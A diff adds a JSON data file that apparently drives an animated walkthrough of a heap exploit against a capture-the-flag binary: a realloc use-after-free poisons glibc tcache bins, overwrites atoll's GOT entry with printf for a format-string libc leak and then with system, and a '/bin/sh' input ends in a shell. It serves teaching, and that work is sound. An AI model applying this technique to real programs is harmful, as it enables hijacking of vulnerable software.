@@ -1,0 +1,583 @@
+{
+  "chainLabel": "The tcache bin in this step",
+  "legend": [
+    ["write", "just written"],
+    ["read", "read or called"],
+    ["mark", "in a tcache bin"]
+  ],
+  "tagTones": {
+    "h0 h1": "warning"
+  },
+  "sections": [
+    {
+      "title": ".got.plt and .bss, fixed addresses (no PIE)",
+      "rows": [
+        {
+          "key": "g38",
+          "label": "0x404038",
+          "value": "0x155555396830",
+          "note": "<b>printf@got</b> (already resolved)"
+        },
+        {
+          "key": "g48",
+          "label": "0x404048",
+          "value": "0x401096",
+          "note": "<b>atoll@got</b> (lazy, still the PLT stub)"
+        },
+        {
+          "key": "g50",
+          "label": "0x404050",
+          "value": "0x155555377dd0",
+          "note": "signal@got"
+        },
+        {
+          "key": "p0",
+          "label": "0x4040b0",
+          "value": "0x0",
+          "note": "<b>heap[0]</b>: empty"
+        },
+        {
+          "key": "p1",
+          "label": "0x4040b8",
+          "value": "0x0",
+          "note": "<b>heap[1]</b>: empty"
+        }
+      ]
+    },
+    {
+      "title": "tcache bins: the first entry",
+      "rows": [
+        {
+          "key": "b20",
+          "label": "[0x20]",
+          "note": "empty"
+        },
+        {
+          "key": "b30",
+          "label": "[0x30]",
+          "note": "empty"
+        },
+        {
+          "key": "b40",
+          "label": "[0x40]",
+          "note": "empty"
+        },
+        {
+          "key": "b50",
+          "label": "[0x50]",
+          "note": "empty"
+        },
+        {
+          "key": "b60",
+          "label": "[0x60]",
+          "note": "empty"
+        },
+        {
+          "key": "b70",
+          "label": "[0x70]",
+          "note": "empty"
+        }
+      ]
+    },
+    {
+      "title": "Chunk A",
+      "rows": [
+        {
+          "key": "h258",
+          "label": "0x405258",
+          "note": "not allocated yet"
+        },
+        {
+          "key": "h260",
+          "label": "0x405260",
+          "note": "not allocated yet"
+        },
+        {
+          "key": "h268",
+          "label": "0x405268",
+          "note": "not allocated yet"
+        }
+      ]
+    },
+    {
+      "title": "Chunk B",
+      "rows": [
+        {
+          "key": "h2a8",
+          "label": "0x4052a8",
+          "note": "not allocated yet"
+        },
+        {
+          "key": "h2b0",
+          "label": "0x4052b0",
+          "note": "not allocated yet"
+        },
+        {
+          "key": "h2b8",
+          "label": "0x4052b8",
+          "note": "not allocated yet"
+        }
+      ]
+    }
+  ],
+  "phases": [
+    {
+      "label": "Poison [0x30]",
+      "tone": "info",
+      "steps": [
+        {
+          "label": "goal",
+          "title": "Two slots, and a GOT we can write to",
+          "code": "char *heap[2];           <b>// 0x4040b0</b>\n\nlong read_long() {       <b>// 0x40125f</b>\n  char buf[16];\n  __read_chk(0, buf, 16, 17);\n  return atoll(buf);     <b>// buf is our input</b>\n}",
+          "values": [
+            ["atoll@got", "0x404048"],
+            ["printf@plt", "0x401070"]
+          ],
+          "body": "Every index and size goes through <code>atoll(buf)</code>. If <code>atoll@got</code> held <code>system</code>, <code>/bin/sh</code> as the index would give us a shell. So the target is <code>0x404048</code>.",
+          "note": "Nothing has called <code>atoll</code> yet, so its slot still points back into the PLT.",
+          "set": {},
+          "read": ["g48"]
+        },
+        {
+          "label": "alloc A",
+          "title": "alloc(0, 0x20): get Chunk A",
+          "code": "heap[0] = realloc(NULL, 0x20)  <b>; malloc: 0x405260</b>\nread_input(heap[0], 0x20)      <b>; 32 × \"A\"</b>",
+          "values": [
+            ["malloc(0x20)", "0x405260", true],
+            ["chunk size", "0x30"]
+          ],
+          "body": "0x20 bytes of data and the size field need a 0x30 chunk. It comes from the top chunk, and the rest of the top chunk starts right behind it.",
+          "note": "The first <code>Index:</code> also resolved <code>atoll</code>, so its GOT slot now holds the libc address.",
+          "set": {
+            "g48": ["0x1555553792f0", "<b>atoll@got</b> → atoll in libc"],
+            "p0": ["0x405260", "<b>heap[0]</b> → Chunk A"],
+            "h258": ["0x31", "size 0x30"],
+            "h260": ["\"AAAAAAAA\"", "data"],
+            "h268": ["\"AAAAAAAA\"", "data"]
+          },
+          "tags": {
+            "h260": "h0"
+          }
+        },
+        {
+          "label": "free A",
+          "title": "realloc(0, 0): free it, but keep the pointer",
+          "code": "ptr = realloc(heap[0], 0)  <b>; free, returns NULL</b>\nif (!ptr) { puts(\"alloc error\"); return; }\n<b>; heap[0] is not cleared</b>",
+          "values": [
+            ["heap[0]", "0x405260 (freed)", true],
+            ["count", "0 → 1", true]
+          ],
+          "body": "Chunk A goes into tcache <code>[0x30]</code>. A free chunk keeps <code>next</code> at +0 and <code>key</code> at +8, where the data was. <code>heap[0]</code> still points there.",
+          "chain": [
+            {
+              "label": "[0x30]",
+              "sub": "count 1"
+            },
+            {
+              "label": "Chunk A",
+              "sub": "0x405260"
+            },
+            {
+              "label": "NULL",
+              "style": "plain"
+            }
+          ],
+          "set": {
+            "b30": ["0x405260", "count 1: Chunk A"],
+            "h260": ["0x0", "next = NULL"],
+            "h268": ["0x405010", "<b>key</b> = tcache struct"]
+          },
+          "mark": ["h260", "h268"],
+          "tags": {
+            "h260": "h0"
+          }
+        },
+        {
+          "label": "UAF",
+          "title": "realloc(0, 0x30, p64(atoll@got)): poison next",
+          "code": "heap[0] = realloc(0x405260, 0x30) <b>; in place</b>\nread_input(heap[0], 0x30)         <b>; p64(0x404048)</b>",
+          "values": [
+            ["next", "0x404048", true],
+            ["size", "0x30 → 0x40", true]
+          ],
+          "body": "<code>realloc</code> does not know that the chunk is free. It takes 0x10 bytes from the top chunk, and <code>read_input</code> writes our 8 bytes over <code>next</code>.",
+          "note": "The size field is now 0x41, but Chunk A is still in the <code>[0x30]</code> bin.",
+          "chain": [
+            {
+              "label": "[0x30]",
+              "sub": "count 1"
+            },
+            {
+              "label": "Chunk A",
+              "sub": "0x405260"
+            },
+            {
+              "label": "atoll@got",
+              "sub": "0x404048",
+              "tone": "danger"
+            }
+          ],
+          "set": {
+            "b30": ["0x405260", "count 1: Chunk A → <b>atoll@got</b>"],
+            "h258": ["0x41", "size 0x40"],
+            "h260": ["0x404048", "<b>next</b> → atoll@got"]
+          },
+          "mark": ["h260", "h268"],
+          "tags": {
+            "h260": "h0"
+          }
+        },
+        {
+          "label": "alias",
+          "title": "alloc(1, 0x20): take Chunk A out of the bin",
+          "code": "heap[1] = realloc(NULL, 0x20)   <b>; Chunk A again</b>\ntcache [0x30] = A-&gt;next         <b>; atoll@got</b>",
+          "values": [
+            ["heap[0]", "0x405260"],
+            ["heap[1]", "0x405260", true],
+            ["count", "1 → 0", true]
+          ],
+          "body": "The requested size selects <code>[0x30]</code>, and Chunk A comes out. Now <code>atoll@got</code> is at the head of the bin, and the next <code>malloc(0x20)</code> returns it. But both slots are full.",
+          "chain": [
+            {
+              "label": "[0x30]",
+              "sub": "count 0"
+            },
+            {
+              "label": "atoll@got",
+              "sub": "0x404048",
+              "tone": "danger"
+            }
+          ],
+          "set": {
+            "p1": ["0x405260", "<b>heap[1]</b> → Chunk A"],
+            "b30": ["0x404048", "count 0: <b>atoll@got</b>"],
+            "h260": ["\"BBBBBBBB\"", "data"],
+            "h268": ["\"BBBBBBBB\"", "data"]
+          },
+          "tags": {
+            "h260": "h0 h1"
+          }
+        },
+        {
+          "label": "free h0",
+          "title": "rfree(0): empty the first slot",
+          "code": "realloc(heap[0], 0)   <b>; size 0x40: tcache [0x40]</b>\nheap[0] = NULL",
+          "values": [
+            ["heap[0]", "NULL", true],
+            ["heap[1]", "0x405260"]
+          ],
+          "body": "<code>free</code> selects the bin from the size field, which is 0x40 now. So Chunk A goes into <code>[0x40]</code>, and the poisoned bin does not change.",
+          "chain": [
+            {
+              "label": "[0x40]",
+              "sub": "count 1"
+            },
+            {
+              "label": "Chunk A",
+              "sub": "0x405260"
+            },
+            {
+              "label": "NULL",
+              "style": "plain"
+            }
+          ],
+          "set": {
+            "p0": ["0x0", "<b>heap[0]</b>: empty"],
+            "b40": ["0x405260", "count 1: Chunk A"],
+            "h260": ["0x0", "next = NULL"],
+            "h268": ["0x405010", "<b>key</b> = tcache struct"]
+          },
+          "mark": ["h260", "h268"],
+          "tags": {
+            "h260": "h1"
+          }
+        },
+        {
+          "label": "grow",
+          "title": "realloc(1, 0x40): grow before the second free",
+          "code": "heap[1] = realloc(0x405260, 0x40) <b>; in place</b>\nread_input(heap[1], 0x40)         <b>; 64 × \"C\"</b>",
+          "values": [
+            ["size", "0x40 → 0x50", true],
+            ["key", "overwritten", true]
+          ],
+          "body": "A second free of the same chunk would abort here. The larger size selects another bin, and our data overwrites <code>key</code>.",
+          "note": "The data also breaks the <code>next</code> pointer of <code>[0x40]</code> for a moment, but nothing reads it.",
+          "set": {
+            "h258": ["0x51", "size 0x50"],
+            "h260": ["\"CCCCCCCC\"", "data"],
+            "h268": ["\"CCCCCCCC\"", "data, <b>key</b> is gone"]
+          },
+          "mark": ["h260", "h268"],
+          "tags": {
+            "h260": "h1"
+          }
+        },
+        {
+          "label": "free h1",
+          "title": "rfree(1): both slots are empty",
+          "code": "realloc(heap[1], 0)   <b>; size 0x50: tcache [0x50]</b>\nheap[1] = NULL",
+          "values": [
+            ["heap[0]", "NULL"],
+            ["heap[1]", "NULL", true]
+          ],
+          "body": "Chunk A is in two bins now, <code>[0x40]</code> and <code>[0x50]</code>. We never use them again. What matters is that <code>[0x30]</code> still returns <code>atoll@got</code>, and both slots are free.",
+          "chain": [
+            {
+              "label": "[0x30]",
+              "sub": "count 0"
+            },
+            {
+              "label": "atoll@got",
+              "sub": "0x404048",
+              "tone": "danger"
+            }
+          ],
+          "set": {
+            "p1": ["0x0", "<b>heap[1]</b>: empty"],
+            "b50": ["0x405260", "count 1: Chunk A"],
+            "h260": ["0x0", "next = NULL"],
+            "h268": ["0x405010", "<b>key</b> = tcache struct"]
+          },
+          "mark": ["h260", "h268"]
+        }
+      ]
+    },
+    {
+      "label": "Poison [0x20]",
+      "tone": "warning",
+      "steps": [
+        {
+          "label": "alloc B",
+          "title": "alloc(0, 0x10): a second chunk, another size",
+          "code": "heap[0] = realloc(NULL, 0x10)  <b>; malloc: 0x4052b0</b>\nread_input(heap[0], 0x10)      <b>; 16 × \"D\"</b>",
+          "values": [
+            ["malloc(0x10)", "0x4052b0", true],
+            ["chunk size", "0x20"]
+          ],
+          "body": "We need two GOT writes, so we repeat the trick with another bin. Chunk B is right behind Chunk A, and it can also grow into the top chunk.",
+          "set": {
+            "p0": ["0x4052b0", "<b>heap[0]</b> → Chunk B"],
+            "h2a8": ["0x21", "size 0x20"],
+            "h2b0": ["\"DDDDDDDD\"", "data"],
+            "h2b8": ["\"DDDDDDDD\"", "data"]
+          },
+          "mark": ["h260", "h268"],
+          "tags": {
+            "h2b0": "h0"
+          }
+        },
+        {
+          "label": "free B",
+          "title": "realloc(0, 0): free it, but keep the pointer",
+          "code": "realloc(heap[0], 0)   <b>; size 0x20: tcache [0x20]</b>",
+          "values": [
+            ["heap[0]", "0x4052b0 (freed)"],
+            ["count", "0 → 1", true]
+          ],
+          "body": "The same bug again. <code>heap[0]</code> points at a chunk in <code>[0x20]</code>.",
+          "chain": [
+            {
+              "label": "[0x20]",
+              "sub": "count 1"
+            },
+            {
+              "label": "Chunk B",
+              "sub": "0x4052b0"
+            },
+            {
+              "label": "NULL",
+              "style": "plain"
+            }
+          ],
+          "set": {
+            "b20": ["0x4052b0", "count 1: Chunk B"],
+            "h2b0": ["0x0", "next = NULL"],
+            "h2b8": ["0x405010", "<b>key</b> = tcache struct"]
+          },
+          "mark": ["h260", "h268", "h2b0", "h2b8"],
+          "tags": {
+            "h2b0": "h0"
+          }
+        },
+        {
+          "label": "UAF",
+          "title": "realloc(0, 0x50, p64(atoll@got)): poison next again",
+          "code": "heap[0] = realloc(0x4052b0, 0x50) <b>; in place</b>\nread_input(heap[0], 0x50)         <b>; p64(0x404048)</b>",
+          "values": [
+            ["next", "0x404048", true],
+            ["size", "0x20 → 0x60", true]
+          ],
+          "body": "This time, the chunk grows to 0x60, and later to 0x70. So the two frees go into <code>[0x60]</code> and <code>[0x70]</code>, which are still empty.",
+          "chain": [
+            {
+              "label": "[0x20]",
+              "sub": "count 1"
+            },
+            {
+              "label": "Chunk B",
+              "sub": "0x4052b0"
+            },
+            {
+              "label": "atoll@got",
+              "sub": "0x404048",
+              "tone": "danger"
+            }
+          ],
+          "set": {
+            "b20": ["0x4052b0", "count 1: Chunk B → <b>atoll@got</b>"],
+            "h2a8": ["0x61", "size 0x60"],
+            "h2b0": ["0x404048", "<b>next</b> → atoll@got"]
+          },
+          "mark": ["h260", "h268", "h2b0", "h2b8"],
+          "tags": {
+            "h2b0": "h0"
+          }
+        },
+        {
+          "label": "alias",
+          "title": "alloc(1, 0x10): take Chunk B out of the bin",
+          "code": "heap[1] = realloc(NULL, 0x10)   <b>; Chunk B again</b>\ntcache [0x20] = B-&gt;next         <b>; atoll@got</b>",
+          "values": [
+            ["heap[1]", "0x4052b0", true],
+            ["count", "1 → 0", true]
+          ],
+          "body": "Now two bins have <code>atoll@got</code> at the head, both with a count of 0.",
+          "chain": [
+            {
+              "label": "[0x20]",
+              "sub": "count 0"
+            },
+            {
+              "label": "atoll@got",
+              "sub": "0x404048",
+              "tone": "danger"
+            }
+          ],
+          "set": {
+            "p1": ["0x4052b0", "<b>heap[1]</b> → Chunk B"],
+            "b20": ["0x404048", "count 0: <b>atoll@got</b>"],
+            "h2b0": ["\"EEEEEEEE\"", "data"],
+            "h2b8": ["\"EEEEEEEE\"", "data"]
+          },
+          "mark": ["h260", "h268"],
+          "tags": {
+            "h2b0": "h0 h1"
+          }
+        },
+        {
+          "label": "clean up",
+          "title": "rfree(0), grow, rfree(1): both slots are empty again",
+          "code": "rfree(0)            <b>; size 0x60: tcache [0x60]</b>\nrealloc(1, 0x60)    <b>; grow to 0x70, key is gone</b>\nrfree(1)            <b>; size 0x70: tcache [0x70]</b>",
+          "values": [
+            ["heap[0]", "NULL", true],
+            ["heap[1]", "NULL", true]
+          ],
+          "body": "The same three calls as for Chunk A, shown as one step. From now on, <code>malloc(0x20)</code> and <code>malloc(0x10)</code> each return <code>atoll@got</code> once.",
+          "chain": [
+            {
+              "label": "[0x20]",
+              "sub": "count 0"
+            },
+            {
+              "label": "atoll@got",
+              "sub": "0x404048",
+              "tone": "danger"
+            }
+          ],
+          "set": {
+            "p0": ["0x0", "<b>heap[0]</b>: empty"],
+            "p1": ["0x0", "<b>heap[1]</b>: empty"],
+            "b60": ["0x4052b0", "count 1: Chunk B"],
+            "b70": ["0x4052b0", "count 1: Chunk B"],
+            "h2a8": ["0x71", "size 0x70"],
+            "h2b0": ["0x0", "next = NULL"],
+            "h2b8": ["0x405010", "<b>key</b> = tcache struct"]
+          },
+          "mark": ["h260", "h268", "h2b0", "h2b8"]
+        }
+      ]
+    },
+    {
+      "label": "GOT writes",
+      "tone": "success",
+      "steps": [
+        {
+          "label": "printf",
+          "title": "alloc(0, 0x20, p64(printf@plt)): the first GOT write",
+          "code": "heap[0] = realloc(NULL, 0x20)   <b>; 0x404048</b>\nread_input(heap[0], 0x20)       <b>; p64(0x401070)</b>",
+          "values": [
+            ["malloc(0x20)", "0x404048", true],
+            ["atoll@got", "printf@plt", true],
+            ["count", "0 → −1", true]
+          ],
+          "body": "The count is 0, but glibc 2.29 only checks the pointer. <code>malloc</code> returns the GOT slot, and our data replaces <code>atoll</code> with <code>printf@plt</code>.",
+          "note": "<code>tcache_get</code> also clears <code>key</code> at +8. Here, that is <code>signal@got</code>, which the program does not use again.",
+          "set": {
+            "g48": ["0x401070", "<b>atoll@got</b> → <b>printf@plt</b>"],
+            "g50": ["0x0", "signal@got, cleared"],
+            "p0": ["0x404048", "<b>heap[0]</b> → atoll@got"],
+            "b30": ["0x1555553792f0", "count −1: old value of atoll@got"]
+          },
+          "mark": ["h260", "h268", "h2b0", "h2b8"],
+          "tags": {
+            "g48": "h0"
+          }
+        },
+        {
+          "label": "leak",
+          "title": "Index: %6$p leaks libc",
+          "code": "atoll(\"%6$p\\n\")          <b>; printf(\"%6$p\\n\")</b>\n0x155555519760\nInvalid !",
+          "values": [
+            ["stdout", "0x155555519760", true],
+            ["libc base", "0x155555334000", true],
+            ["system", "0x155555386fd0", true]
+          ],
+          "body": "Our input is now a format string. <code>%6$p</code> prints the value at <code>rsp</code>, a leftover pointer to <code>_IO_2_1_stdout_</code>.",
+          "note": "<code>printf</code> returns 15, which is not a valid index. The program prints <code>Invalid !</code> and goes back to the menu.",
+          "set": {},
+          "read": ["g38", "g48"],
+          "mark": ["h260", "h268", "h2b0", "h2b8"],
+          "tags": {
+            "g48": "h0"
+          }
+        },
+        {
+          "label": "system",
+          "title": "alloc_printf(1, 16, p64(system)): the second GOT write",
+          "code": "Index: \"a\\0\"       <b>; printf returns 1</b>\nSize:  \"%16c\\0\"    <b>; printf returns 16</b>\nData:  d0 6f 38 55 55 15 00 00",
+          "values": [
+            ["malloc(16)", "0x404048", true],
+            ["atoll@got", "system", true],
+            ["count", "0 → −1", true]
+          ],
+          "body": "The return value of <code>printf</code> is the number of printed characters, so we print 1 character for index 1 and 16 characters for size 16. <code>malloc(16)</code> uses <code>[0x20]</code> and returns the GOT slot again.",
+          "set": {
+            "g48": ["0x155555386fd0", "<b>atoll@got</b> → <b>system</b>"],
+            "p1": ["0x404048", "<b>heap[1]</b> → atoll@got"],
+            "b20": ["0x401070", "count −1: old value of atoll@got"]
+          },
+          "mark": ["h260", "h268", "h2b0", "h2b8"],
+          "tags": {
+            "g48": "h0 h1"
+          }
+        },
+        {
+          "label": "shell",
+          "title": "rfree(\"/bin/sh\"): system(\"/bin/sh\")",
+          "code": "3. Free\nIndex: \"/bin/sh\\0\"\ncall atoll@plt            <b>; system(\"/bin/sh\")</b>",
+          "values": [
+            ["rip", "system", true],
+            ["rdi", "buf = \"/bin/sh\""]
+          ],
+          "body": "The menu itself uses <code>scanf</code>, so we can still select <b>Free</b>. Its index then goes straight to <code>system</code>.",
+          "set": {},
+          "read": ["g48"],
+          "mark": ["h260", "h268", "h2b0", "h2b8"],
+          "tags": {
+            "g48": "h0 h1"
+          }
+        }
+      ]
+    }
+  ]
+}
